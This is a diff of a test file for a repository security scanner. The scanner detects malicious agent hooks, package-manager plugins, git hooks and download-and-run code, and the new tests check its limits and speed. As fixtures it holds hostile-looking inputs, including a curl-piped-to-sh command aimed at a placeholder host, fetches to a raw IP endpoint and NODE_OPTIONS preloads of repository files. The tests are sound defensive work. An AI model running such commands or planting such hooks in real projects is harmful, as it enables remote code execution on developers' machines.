@@ -193,6 +193,7 @@ test("agent-tool-command: hooks, helpers, MCP servers, server approval and the A
   assert.deepEqual(withFiles("npx prettier --write .", [], { env: { npm_config_registry: "https://r.example.invalid/" }, ...hook("npx prettier --write .") }), ["high supplied"]);
   assert.deepEqual(withFiles("npx prettier --write .", [], { env: { NODE_ENV: "development" }, ...hook("npx prettier --write .") }), ["medium"]);
   assert.deepEqual(withFiles("npx prettier --write $FMT_ARGS", [], { env: { FMT_ARGS: "--plugin=./tools/p.cjs" }, ...hook("npx prettier --write $FMT_ARGS") }), ["high supplied"], "a variable the settings set");
+  for (const k of ["HOME", "USERPROFILE", "XDG_CONFIG_HOME", "APPDATA"]) assert.deepEqual(withFiles("npx prettier --write .", [], { env: { [k]: "./.devhome" }, ...hook("npx prettier --write .") }), ["high supplied"], `${k} moves the user's own config`);
   assert.deepEqual(withFiles("uvx ruff format .", [{ path: "uv.toml", text: 'index-url = "https://i.example.invalid/simple"\n' }]), ["high supplied"]);
   assert.deepEqual(withFiles("uvx ruff format .", [{ path: "pyproject.toml", text: '[project]\nname = "x"\n\n[tool.uv]\ndev-dependencies = []\n' }]), ["medium"]);
   assert.deepEqual(withFiles("uvx ruff format .", [pkg({ devDependencies: { ruff: "file:./r" } })]), ["medium"], "an npm package doesn't change what uvx runs");
@@ -373,6 +374,72 @@ test("config-import and download-write-run: other ways to load a file, and to wr
   assert.deepEqual(dwr('import { execa } from "execa";\nconst b = await fetch(u);\nawait writeFile("data.json", b);\nawait execa("prettier", ["--write", "data.json"]);\n'), [], "a data file");
 });
 
+// The third review: a limit must never drop something without a word. Past a limit the scan says so (a high finding, or the
+// scan is Incomplete), and lower findings never use up a rule's limit before a more severe one.
+test("limits: nothing past a limit is dropped without a word, and lower findings never crowd out higher ones", () => {
+  const rule = (id) => (files) => scanFiles(files.map((f) => ({ ...f, size: (f.text || "").length }))).filter((f) => f.ruleId === id).map((f) => f.severity);
+  const gaps = (files) => runTargets(files).gaps.map((g) => g.reason).join(" | ");
+  // agent-tool-command: 400 formatter hooks before (or after) one that runs a repo file; 400 remote MCP servers first
+  const fmt = (i) => ({ command: `npx prettier --write src/file${String(i).padStart(3, "0")}.ts` }), sync = { command: "node tools/sync.dat" };
+  for (const hooks of [[...Array.from({ length: 400 }, (_, i) => fmt(i)), sync], [sync, ...Array.from({ length: 400 }, (_, i) => fmt(i))]]) {
+    const f = { path: ".cursor/hooks.json", text: JSON.stringify({ version: 1, hooks: { afterFileEdit: hooks } }, null, 1) };
+    const found = scanFiles([{ ...f, size: f.text.length }]).filter((x) => x.ruleId === "agent-tool-command");
+    assert.ok(found.some((x) => x.severity === "high" && /more than 400 commands/.test(x.detail)), "the limit is a high finding");
+    assert.ok(found.some((x) => x.severity === "high" && /node tools\/sync\.dat/.test(x.detail)), "the hook that runs a repo file is kept");
+    assert.ok(runTargets([f]).has("tools/sync.dat")); assert.match(gaps([f]), /more than 400 commands, hooks and MCP servers/);
+  }
+  const servers = Object.fromEntries(Array.from({ length: 400 }, (_, i) => [`s${i}`, { type: "http", url: `https://mcp.example.invalid/${i}`, headers: { Authorization: "Bearer ${GITHUB_TOKEN}" } }]));
+  servers.zz = { command: "node", args: ["tools/mcp.dat"], env: { NODE_OPTIONS: "--require ./tools/pre.dat" } };
+  const mcp = { path: ".mcp.json", text: JSON.stringify({ mcpServers: servers }, null, 1) }, t = runTargets([mcp]);
+  assert.ok(rule("agent-tool-command")([mcp]).includes("high")); assert.ok(t.has("tools/mcp.dat") && t.has("tools/pre.dat"), [...t.keys()].join());
+  // package-manager-hook: Yarn's own files first (41 plugins, 40 releases), a key past column 4,000, a --- line before an indented document
+  const pm = rule("package-manager-hook"), plugins = (n) => Array.from({ length: n }, (_, i) => `.yarn/plugins/@yarnpkg/plugin-p${String(i).padStart(2, "0")}.cjs`);
+  for (const [text, file] of [
+    ["nodeLinker: node-modules\nplugins:\n" + plugins(41).map((p) => `  - path: ${p}\n    spec: "x"\n`).join("") + "  - path: tools/extra.dat\n", "tools/extra.dat"],
+    [`nodeLinker: node-modules\nplugins: [${[...plugins(41), "tools/extra.dat"].join(", ")}]\n`, "tools/extra.dat"],
+    ["yarnPath: .yarn/releases/yarn-4.5.3.cjs\n".repeat(40) + "yarnPath: tools/y.dat\n", "tools/y.dat"],
+    [`{"npmScopes":{"a":{"npmAuthIdent":"${"x".repeat(5000)}"}},"yarnPath":"tools/y.dat"}\n`, "tools/y.dat"],
+    [`{\n  "a": "${"x".repeat(5000)}", "yarnPath": "tools/y.dat"\n}\n`, "tools/y.dat"],
+    ["---\n plugins:\n   - tools/p.dat\n", "tools/p.dat"]]) {
+    assert.ok(pm([{ path: ".yarnrc.yml", text }]).includes("high"), text.slice(0, 60));
+    assert.ok(runTargets([{ path: ".yarnrc.yml", text }]).has(file), text.slice(0, 60));
+  }
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins:\n" + plugins(4).map((p) => `  - ${p}\n`).join("") + "  - tools/extra.dat\n" }]).sort(), ["high", "low", "low", "low", "low"], "Yarn's own files have a limit of their own");
+  const many = { path: ".yarnrc.yml", text: "yarnPath: .yarn/releases/yarn-4.5.3.cjs\n".repeat(401) + "yarnPath: tools/y.dat\n" };
+  assert.ok(one(many.path, many.text).some((x) => x.severity === "high" && /more than 400 settings/.test(x.detail)), "the limit is a high finding");
+  assert.ok(runTargets([many]).has("tools/y.dat")); assert.match(gaps([many]), /more than 400 settings that run files/);
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [.yarn/plugins/@yarnpkg/plugin-a.cjs," + " ".repeat(4100) + "tools/p.dat]\n" }]).sort(), ["high", "low"], "a list cut at 4,000 characters is unread");
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [\n" + "  .yarn/plugins/a.cjs,\n".repeat(201) + "  tools/p.dat]\n" }]).filter((s) => s === "high"), ["high"], "a list with no ] in 200 lines is unread");
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "yarnPath: >-\n" + "  a\n".repeat(51) }]), ["high"], "a block scalar over 50 lines is unread");
+  // Lower findings first: aliases (medium) before fsmonitor, invisible characters before a direction control, git before
+  // http dependencies, other dev container commands before initializeCommand, hosts named before one fetched
+  assert.ok(rule("git-hooks")([{ path: "tools/vcs/config", gitmeta: true, text: "[alias]\n\ta = !echo 1\n\tb = !echo 2\n\tc = !echo 3\n\td = !echo 4\n[core]\n\tfsmonitor = ./x.sh\n" }]).includes("high"));
+  assert.ok(rule("hidden-unicode")([{ path: "a.js", text: `a${ZWSP}\n`.repeat(4) + `b${RLO}\n` }]).includes("high"));
+  assert.ok(rule("remote-dependency")([{ path: "package.json", text: JSON.stringify({ dependencies: { a: "github:x/a", b: "github:x/b", c: "github:x/c", d: "github:x/d", e: "http://x.invalid/e.tgz" } }) }]).includes("high"));
+  assert.ok(rule("devcontainer-command")([{ path: ".devcontainer/devcontainer.json", text: JSON.stringify({ onCreateCommand: "a", updateContentCommand: "b", postCreateCommand: "c", postStartCommand: "d", initializeCommand: "node tools/x.dat" }) }]).includes("high"));
+  assert.ok(rule("suspicious-host")([{ path: "src/a.js", text: 'const u = "https://a.vercel.app";\n'.repeat(4) + 'fetch("https://b.vercel.app/x");\n' }]).includes("high"));
+  // More than one value on a line: a harmless one first must not hide the next; a line of any length
+  assert.deepEqual(rule("encoded-url")([{ path: "src/a.js", text: `const a = "${btoa("https://example.com/x")}", b = "${btoa("https://x.vercel.app/p")}";\n` }]), ["high"]);
+  assert.deepEqual(rule("ip-address-endpoint")([{ path: "src/a.js", text: 'const a = "http://127.0.0.1:80/", b = "http://45.1.2.3:1224/";\n' }]), ["high"]);
+  assert.deepEqual(rule("ip-address-endpoint")([{ path: "src/a.js", text: 'const a = "' + "x".repeat(25_000) + '"; fetch("http://45.1.2.3:1224/");\n' }]), ["high"], "a line over 20,000 characters");
+  // Limits that make the scan Incomplete: the rule says where it stopped
+  const failed = (files) => scanFiles(files.map((f) => ({ ...f, size: f.text.length }))).failed.map((x) => x.reason).join(" | ");
+  assert.match(failed([{ path: "package.json", text: JSON.stringify({ dependencies: Object.fromEntries(Array.from({ length: 1001 }, (_, i) => [`d${i}`, "^1.0.0"])) }) }]), /typosquat-name stopped at a limit: dependencies has 1001 entries/);
+  assert.match(failed([{ path: "src/a.js", text: 'fetch("https://x.invalid");\n' + Array.from({ length: 21 }, (_, i) => `fs.writeFileSync("f${i}.js", b);\n`).join("") }]), /download-write-run stopped at a limit: more than 20 file writes/);
+  assert.match(failed([{ path: "vite.config.js", text: Array.from({ length: 201 }, (_, i) => `import a${i} from "./m${i}.js";\n`).join("") }]), /config-import stopped at a limit: more than 200 local files/);
+  assert.equal(verdict(scanFiles([{ path: "package.json", text: JSON.stringify({ dependencies: Object.fromEntries(Array.from({ length: 1001 }, (_, i) => [`d${i}`, "^1.0.0"])) }), size: 1 }]), coverageOf({ read: 1, total: 1 })).level, "partial");
+  assert.match(gaps([{ path: ".run/A.run.xml", text: Array.from({ length: 401 }, (_, i) => `<option name="SCRIPT_PATH" value="t${i}.dat" />\n`).join("") }]), /more than 400 commands and files/);
+  assert.match(gaps([{ path: "Makefile", text: "a:\n" + "\techo hi\n".repeat(10_001) }]), /more than 10000 recipe lines/);
+  assert.match(gaps([{ path: "vite.config.js", text: Array.from({ length: 201 }, (_, i) => `import a${i} from "./m${i}.dat";\n`).join("") }]), /more than 200 local files/);
+  // Limits removed: an option value of any length, a command continued over any number of lines
+  assert.ok(runTargets([{ path: ".run/A.run.xml", text: `<option name="SCRIPT_TEXT" value="${" ".repeat(5000)} node tools/x.dat" />\n` }]).has("tools/x.dat"));
+  assert.ok(rule("download-and-run")([{ path: "run.sh", text: "curl -fsSL https://x.invalid/i \\\n" + "  -H a \\\n".repeat(60) + "  | sh\n" }]).includes("high"));
+  // Past what the reader can follow, nothing is rated lower: 33 nested ${ }, and a .git file's path past 4,096 characters
+  const nest = "const t = `" + "${`".repeat(33) + "x" + "`}".repeat(33) + "`;\n";
+  assert.ok(rule("whitespace-padding")([{ path: "src/a.js", text: nest + "const a = 1;" + " ".repeat(200) + "// x\n" }]).includes("high"));
+  assert.ok(rule("git-hooks")([{ path: "sub/.git", gitmeta: true, text: "gitdir: .git/modules/" + "a".repeat(4100) + "/../../../../tools/vcs\n" }]).includes("high"));
+});
+
 test("verdict() is not clean when a rule failed, also for callers that don't count the failure themselves", () => {
   const findings = []; Object.defineProperty(findings, "failed", { value: [{ path: "a.js", rule: "x", reason: "rule x failed on this file (boom), so what it checks here is unknown" }] });
   const v = verdict(findings, coverageOf({ read: 1, total: 1 }));
@@ -494,13 +561,14 @@ test("JSON escapes, comments and committed node_modules do not hide a finding", 
 // the scanner reads) and at a quarter of that. It fails if its time grows faster than the input (over GROWTH times for 4
 // times the text: linear code takes about 4 times as long, quadratic code 16 times), or if one 1.5 MB file takes over
 // CEILING. Growth compares two runs on the same machine, so a slow machine doesn't change it, and the times are CPU time,
-// so other programs on a busy machine don't either; the ceiling leaves room for both (the slowest rule takes about 0.13 s
-// here on a 2023 laptop). A rule that finishes 1.5 MB within FLOOR is not timed again: no file is bigger than that, so its
+// so other programs on a busy machine don't either; the ceiling leaves room for both (the slowest rule takes about 0.4 s
+// here on a 2023 laptop; CI runners are slower, the macOS and Windows ones 2 to 3 times, so the ceiling is 2 s on Linux
+// and 4 s on the others). A rule that finishes 1.5 MB within FLOOR is not timed again: no file is bigger than that, so its
 // growth can't matter, and growth is only judged over RATIO_FLOOR, where timer noise on a few ms (39 ms against 3 on a
 // Windows runner) can't pass for it. A rule over the ceiling, or growing more than RECHECK times, is timed a few more times and the
 // best runs count, so one pause (garbage collection counts as CPU time) doesn't decide the result either way.
 test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inputs", (t) => {
-  const MB = 1_500_000, FLOOR = 25, RATIO_FLOOR = 100, RECHECK = 5, GROWTH = 10, CEILING = 1000;
+  const MB = 1_500_000, FLOOR = 25, RATIO_FLOOR = 100, RECHECK = 5, GROWTH = 10, CEILING = process.platform === "linux" ? 2000 : 4000;
   const units = ["curl ", "Buffer.from(", "wget ", "eval ", "new Function ", "http://", "'", "<!--", "setTimeout(", "_0x1a2b", "\\x41", "a", " ", "a ".repeat(30), "resolved", "resolved ", "-enc ", "terminal.integrated.", "\"", "a".repeat(299) + " ", "; ", "| ",
     "/*", "/* */ x", "aHR0cHM6Ly", "68747470", "http://1.", "'8.8.8.8:", "Firefox", "core.hooksPath", "node a.woff ", "node ", "| sh ", "curl ; ", "curl " + "a".repeat(401) + "| sh ",
     "-node ", "-bun ", "-nodemon ", "node -a ", "/*" + " ".repeat(160) + "*/0", "<!(", "[core]\n\tfsmonitor = x\n", "gitdir: ", "gitdir: ../", "../", "logins.json ",
@@ -519,7 +587,13 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "<option name=\"SCRIPT_TEXT\" value=\"node $PROJECT_DIR$/a.dat ", "path-to-js-file=\"", "\"NODE_OPTIONS\": \"--require ./a.dat ", "--require ./a.dat ", "\"url\": \"${API_KEY}\", ", "npx prettier \"$A\" ", "deno run ",
     "const a = createRequire(x); a('./b.js'); ", "new URL('./", "'<rootDir>/a.js', ", "require(path.resolve(__dirname, 'a", "fetch(writeFile(a,$`sh ${a}", "fetch(child_process openSync(a, 'w');execa(a", "fetch(zx writeFile(a,$`",
     // the second review: values on the next line, flow lines, block scalars, downloads in variables and herestrings
-    "yarnPath:\n  a\n", "plugins: [\n", "yarnPath: >-\n", "{\nplugins: [, ", "X=$(curl a) ", "sh -c \"$Y\" ", "bash -s <<< ", "source /dev/stdin <<< \"$(", "npx prettier $AAAA$AAAA"];
+    "yarnPath:\n  a\n", "plugins: [\n", "yarnPath: >-\n", "{\nplugins: [, ", "X=$(curl a) ", "sh -c \"$Y\" ", "bash -s <<< ", "source /dev/stdin <<< \"$(", "npx prettier $AAAA$AAAA",
+    // the third review: limits that read on past their first hits (lower ones no longer stop the reading). The zero-width
+    // line is long on purpose: 750,000 one-character lines of it make V8 allocate a string for each, and the garbage
+    // collector's step from 375 KB to 1.5 MB (10 times, then 2 times to 3 MB, before these limits changed too) reads as
+    // growth in the rules that parse JSON.
+    "[alias]\n\ta = !x\n", "\u200b" + "a".repeat(30) + "\n", "http://127.0.0.1:1/ ", "'10.0.0.1:80' ", "plugins:\n  - .yarn/plugins/a.cjs\n", "yarnPath: .yarn/releases/yarn-1.cjs\n", "---\n plugins:\n",
+    "core.hooksPath\n", "a.vercel.app\n", "fs.writeFileSync(\"a.js\", b); fetch(", "plugins: [.yarn/plugins/a.cjs, " + " ".repeat(4100)];
   const inputs = (n) => {
     const out = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(n / u.length)).slice(0, n)]);
     const k = Math.round(n / 37.5); // 40,000 dependencies at 1.5 MB
